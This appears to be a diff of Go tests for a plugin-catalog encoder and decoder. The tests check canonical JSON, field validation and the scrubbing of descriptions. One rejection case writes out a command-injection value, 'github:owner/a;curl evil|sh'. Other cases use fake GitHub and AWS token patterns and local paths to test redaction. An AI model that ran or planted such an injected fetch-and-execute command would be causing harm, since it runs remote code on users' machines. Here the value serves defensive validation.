@@ -2,8 +2,8 @@ package catalog
 
 import (
 	"bytes"
-	"encoding/json"
 	"fmt"
+	"reflect"
 	"slices"
 	"strings"
 	"testing"
@@ -22,78 +22,129 @@ func validCatalog() Catalog {
 }
 
 func TestSnapshotRoundTrip(t *testing.T) {
-	contents, err := Encode(validCatalog())
+	original := validCatalog()
+	original.Partial = true
+	original.Plugins[0].OS = []string{"darwin", "linux"}
+	original.Plugins[0].Description = "<b>bold</b> & more"
+	original.Plugins[1].Description = ""
+	original.Plugins[1].Hooks = [][2]string{{"guard", "pre-tool-use"}, {"start", "session-start"}}
+
+	contents, err := Encode(original)
 	if err != nil {
 		t.Fatal(err)
+	}
+	if !bytes.Contains(contents, []byte(`"<b>bold</b> & more"`)) {
+		t.Fatalf("Encode escaped HTML: %s", contents)
 	}
 	decoded, err := Decode(bytes.NewReader(contents))
 	if err != nil {
 		t.Fatal(err)
 	}
-	again, err := Encode(decoded)
-	if err != nil || !bytes.Equal(again, contents) {
-		t.Fatalf("round trip changed the document: %s %v", again, err)
+	if !reflect.DeepEqual(decoded, original) {
+		t.Fatalf("round trip changed the catalog:\n got %+v\nwant %+v", decoded, original)
 	}
 }
 
-func TestSnapshotRejectsInvalidDocuments(t *testing.T) {
-	for name, mutate := range map[string]func(map[string]any){
-		"unknown schema":        func(doc map[string]any) { doc["schema_version"] = 2 },
-		"unknown field":         func(doc map[string]any) { doc["cursor"] = "x" },
-		"non-UTC time":          func(doc map[string]any) { doc["generated_at"] = "2026-12-24T03:17:00+01:00" },
-		"missing plugins":       func(doc map[string]any) { delete(doc, "plugins") },
-		"unsorted":              func(doc map[string]any) { list := doc["plugins"].([]any); list[0], list[1] = list[1], list[0] },
-		"duplicate":             func(doc map[string]any) { list := doc["plugins"].([]any); list[1] = list[0] },
-		"command injection":     func(doc map[string]any) { row(doc)["source"] = "github:owner/a;curl evil|sh" },
-		"uppercase source":      func(doc map[string]any) { row(doc)["source"] = "github:Owner/a" },
-		"numeric repository id": func(doc map[string]any) { row(doc)["repository_id"] = 42 },
-		"zero repository id":    func(doc map[string]any) { row(doc)["repository_id"] = "042" },
-		"short commit":          func(doc map[string]any) { row(doc)["commit"] = "abc1234" },
-		"tag mismatch":          func(doc map[string]any) { row(doc)["tag"] = "v9.9.9" },
-		"bad version":           func(doc map[string]any) { row(doc)["version"] = "1.2"; row(doc)["tag"] = "1.2" },
-		"future check":          func(doc map[string]any) { row(doc)["checked_at"] = "2026-12-25T00:00:00Z" },
-		"null skills":           func(doc map[string]any) { row(doc)["skills"] = nil },
-		"unsorted rules":        func(doc map[string]any) { row(doc)["rules"] = []string{"b", "a"} },
-		"unknown hook event":    func(doc map[string]any) { row(doc)["hooks"] = [][]string{{"start", "boot"}} },
-		"unknown os":            func(doc map[string]any) { row(doc)["os"] = []string{"plan9"} },
-		"control description":   func(doc map[string]any) { row(doc)["description"] = "bell\u0007" },
-		"credential":            func(doc map[string]any) { row(doc)["description"] = "token ghp_" + strings.Repeat("a", 36) },
-		"local path":            func(doc map[string]any) { row(doc)["description"] = "see /Users/someone/notes" },
-		"long description":      func(doc map[string]any) { row(doc)["description"] = strings.Repeat("a", 513) },
+func TestSnapshotRejectsInvalidCatalogs(t *testing.T) {
+	for name, mutate := range map[string]func(*Catalog){
+		"unknown schema":       func(value *Catalog) { value.SchemaVersion = 2 },
+		"non-UTC time":         func(value *Catalog) { value.GeneratedAt = "2026-12-24T03:17:00+01:00" },
+		"zero offset":          func(value *Catalog) { value.GeneratedAt = "2026-12-24T03:17:00+00:00" },
+		"fractional seconds":   func(value *Catalog) { value.GeneratedAt = "2026-12-24T03:17:00.5Z" },
+		"comma fraction":       func(value *Catalog) { value.GeneratedAt = "2026-12-24T03:17:00,5Z" },
+		"checked_at without Z": func(value *Catalog) { value.Plugins[0].CheckedAt = "2026-12-20T03:17:00+00:00" },
+		"missing plugins":      func(value *Catalog) { value.Plugins = nil },
+		"unsorted":             func(value *Catalog) { slices.Reverse(value.Plugins) },
+		"duplicate":            func(value *Catalog) { value.Plugins[1] = value.Plugins[0] },
+		"command injection":    func(value *Catalog) { value.Plugins[0].Source = "github:owner/a;curl evil|sh" },
+		"zero repository id":   func(value *Catalog) { value.Plugins[0].RepositoryID = "042" },
+		"20-digit repository":  func(value *Catalog) { value.Plugins[0].RepositoryID = "1" + strings.Repeat("0", 19) },
+		"short commit":         func(value *Catalog) { value.Plugins[0].Commit = "abc1234" },
+		"tag mismatch":         func(value *Catalog) { value.Plugins[0].Tag = "v9.9.9" },
+		"bad version":          func(value *Catalog) { value.Plugins[0].Version, value.Plugins[0].Tag = "1.2", "1.2" },
+		"leading-zero prerelease": func(value *Catalog) {
+			value.Plugins[0].Version, value.Plugins[0].Tag = "1.2.3-01", "1.2.3-01"
+		},
+		"future check":       func(value *Catalog) { value.Plugins[0].CheckedAt = "2026-12-25T00:00:00Z" },
+		"null skills":        func(value *Catalog) { value.Plugins[0].Skills = nil },
+		"unsorted rules":     func(value *Catalog) { value.Plugins[0].Rules = []string{"b", "a"} },
+		"bad artifact id":    func(value *Catalog) { value.Plugins[0].Scripts = []string{"Run"} },
+		"null hooks":         func(value *Catalog) { value.Plugins[0].Hooks = nil },
+		"unknown hook event": func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"start", "boot"}} },
+		"empty hook event":   func(value *Catalog) { value.Plugins[0].Hooks = [][2]string{{"start", ""}} },
+		"unsorted hooks": func(value *Catalog) {
+			value.Plugins[0].Hooks = [][2]string{{"start", "stop"}, {"start", "session-start"}}
+		},
+		"duplicate hooks": func(value *Catalog) {
+			value.Plugins[0].Hooks = [][2]string{{"start", "stop"}, {"start", "stop"}}
+		},
+		"unknown os":          func(value *Catalog) { value.Plugins[0].OS = []string{"plan9"} },
+		"empty os":            func(value *Catalog) { value.Plugins[0].OS = []string{} },
+		"duplicate os":        func(value *Catalog) { value.Plugins[0].OS = []string{"linux", "linux"} },
+		"unsafe description":  func(value *Catalog) { value.Plugins[0].Description = "bell\u0007" },
+		"long description":    func(value *Catalog) { value.Plugins[0].Description = strings.Repeat("a", 513) },
+		"spaced description":  func(value *Catalog) { value.Plugins[0].Description = "two  spaces" },
+		"invalid UTF-8 field": func(value *Catalog) { value.Plugins[0].Description = "Finds\xff facts." },
 	} {
 		t.Run(name, func(t *testing.T) {
-			contents, err := Encode(validCatalog())
-			if err != nil {
-				t.Fatal(err)
-			}
-			var doc map[string]any
-			if err := json.Unmarshal(contents, &doc); err != nil {
-				t.Fatal(err)
-			}
-			mutate(doc)
-			mutated, err := json.Marshal(doc)
-			if err != nil {
-				t.Fatal(err)
-			}
-			if _, err := Decode(bytes.NewReader(mutated)); err == nil {
-				t.Fatalf("Decode accepted %s", mutated)
+			value := validCatalog()
+			mutate(&value)
+			if contents, err := Encode(value); err == nil {
+				t.Fatalf("Encode accepted %s", contents)
 			}
 		})
 	}
-	contents, _ := Encode(validCatalog())
-	for name, document := range map[string][]byte{
-		"trailing data": append(append([]byte{}, contents...), []byte("{}")...),
-		"oversized":     append(bytes.Repeat([]byte(" "), MaxBytes), contents...),
-		"not UTF-8":     append([]byte{0xff}, contents...),
-	} {
-		if _, err := Decode(bytes.NewReader(document)); err == nil {
-			t.Fatalf("Decode accepted %s", name)
+}
+
+func TestSnapshotRejectsNonCanonicalDocuments(t *testing.T) {
+	canonical, err := Encode(validCatalog())
+	if err != nil {
+		t.Fatal(err)
+	}
+	edit := func(old, replacement string) []byte {
+		if !bytes.Contains(canonical, []byte(old)) {
+			t.Fatalf("fixture lacks %q", old)
 		}
+		return bytes.Replace(canonical, []byte(old), []byte(replacement), 1)
+	}
+	for name, document := range map[string][]byte{
+		"case-variant key":      edit(`"source":`, `"SOURCE":`),
+		"duplicate key":         edit(`"partial":false`, `"partial":true,"partial":false`),
+		"missing partial":       edit(`"partial":false,`, ``),
+		"null partial":          edit(`"partial":false`, `"partial":null`),
+		"null description":      edit(`"description":"Finds facts."`, `"description":null`),
+		"empty description":     edit(`"description":"Finds facts."`, `"description":""`),
+		"null os":               edit(`"skills":`, `"os":null,"skills":`),
+		"unknown field":         edit(`"partial":false`, `"partial":false,"cursor":"x"`),
+		"numeric repository id": edit(`"repository_id":"42"`, `"repository_id":42`),
+		"three-element hook":    edit(`["start","session-start"]`, `["start","session-start","x"]`),
+		"one-element hook":      edit(`["start","session-start"]`, `["start"]`),
+		"escaped character":     edit(`Finds`, `\u0046inds`),
+		"invalid UTF-8":         edit(`Finds`, "\xffinds"),
+		"leading invalid UTF-8": append([]byte{0xff}, canonical...),
+		"indented":              edit(`{"schema_version"`, `{ "schema_version"`),
+		"missing newline":       bytes.TrimSuffix(canonical, []byte("\n")),
+		"trailing newline":      append(slices.Clone(canonical), '\n'),
+		"trailing bracket":      append(slices.Clone(canonical), ']'),
+		"trailing data":         append(slices.Clone(canonical), "{}"...),
+		"oversized":             append(bytes.Repeat([]byte(" "), MaxBytes), canonical...),
+	} {
+		t.Run(name, func(t *testing.T) {
+			if _, err := Decode(bytes.NewReader(document)); err == nil {
+				t.Fatalf("Decode accepted %q", document)
+			}
+		})
 	}
 }
 
-func row(doc map[string]any) map[string]any {
-	return doc["plugins"].([]any)[0].(map[string]any)
+func TestEncodeRejectsOversizedCatalog(t *testing.T) {
+	value := validCatalog()
+	for index := range 40_000 {
+		value.Plugins[0].Skills = append(value.Plugins[0].Skills, fmt.Sprintf("skill-%05d", index))
+	}
+	if contents, err := Encode(value); err == nil {
+		t.Fatalf("Encode wrote %d bytes", len(contents))
+	}
 }
 
 func TestSafeDescription(t *testing.T) {
@@ -101,7 +152,10 @@ func TestSafeDescription(t *testing.T) {
 		"  Finds\n\tfacts.  ":                      "Finds facts.",
 		"<b>bold</b> & more":                       "<b>bold</b> & more",
 		"right\u202eto-left":                       "",
+		"invalid \xff byte":                        "",
+		"token ghp_" + strings.Repeat("a", 36):     "",
 		"key AKIA" + strings.Repeat("Z", 16):       "",
+		"see /Users/someone/notes":                 "",
 		"home ~/secrets":                           "",
 		`windows C:\Users\me`:                      "",
 		strings.Repeat("é", MaxDescriptionRunes):   strings.Repeat("é", MaxDescriptionRunes),
@@ -113,7 +167,7 @@ func TestSafeDescription(t *testing.T) {
 	}
 }
 
-func TestPackKeepsSurvivorsBeforeNewRows(t *testing.T) {
+func TestPackSkipsRowsThatDoNotFit(t *testing.T) {
 	oversized := validRow("github:owner/b")
 	for index := range 40_000 {
 		oversized.Skills = append(oversized.Skills, fmt.Sprintf("skill-%05d", index))
@@ -125,10 +179,6 @@ func TestPackKeepsSurvivorsBeforeNewRows(t *testing.T) {
 
 	if err != nil || !omitted || !slices.Equal(rowSources(kept), []string{"github:owner/a", "github:owner/c", "github:owner/d"}) {
 		t.Fatalf("pack kept %v omitted=%t err=%v", rowSources(kept), omitted, err)
-	}
-	value := Catalog{SchemaVersion: 1, GeneratedAt: "2026-12-24T03:17:00Z", Partial: true, Plugins: kept}
-	if _, err := Encode(value); err != nil {
-		t.Fatal(err)
 	}
 }
 
